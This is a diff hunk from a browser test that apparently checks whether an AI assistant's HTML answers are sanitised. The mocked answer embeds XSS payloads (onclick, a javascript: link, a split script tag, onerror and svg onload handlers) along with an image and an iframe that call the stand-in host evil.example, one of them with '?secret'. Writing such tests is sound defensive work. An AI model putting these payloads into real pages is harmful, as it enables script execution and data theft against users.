@@ -243,7 +243,7 @@ test('answers are HTML that cannot do anything', async () => {
   const requests = []
   page.on('request', request => requests.push(request.url()))
   server.mock.script = [
-    { text: '<p>Working on it.</p>', calls: [js(`return fs.read(${JSON.stringify('app/style.css')})`), js(`return fs.read(${JSON.stringify('app/nope.js')})`), edit('app/prompt.js', 'be bold', 'be wild')] },
+    { text: '<p>Working on it.</p>', calls: [js(`return fs.read(${JSON.stringify('app/style.css')})`), js(`return fs.read(${JSON.stringify('app/nope.js')})`), edit('app/prompt.js', 'a friendly', 'a wild')] },
     { text: `<h3>Done</h3><table border="1"><tr><th>File<th>Change<tr><td><code>prompt.js</code><td>bolder</table>
 <p onclick="top.hit = 1">All <a href="javascript:top.hit = 2">bad</a> and <a href="https://example.com/">good</a>.</p>
 <script>top.hit = 3</scr` + `ipt><img src="x" onerror="top.hit = 4"><img src="https://evil.example/?secret"><svg width="80" height="20" viewBox="0 0 80 20" onload="top.hit = 5"><rect width="80" height="20" fill="teal"/><foreignObject><iframe src="https://evil.example/frame"></iframe></foreignObject></svg>
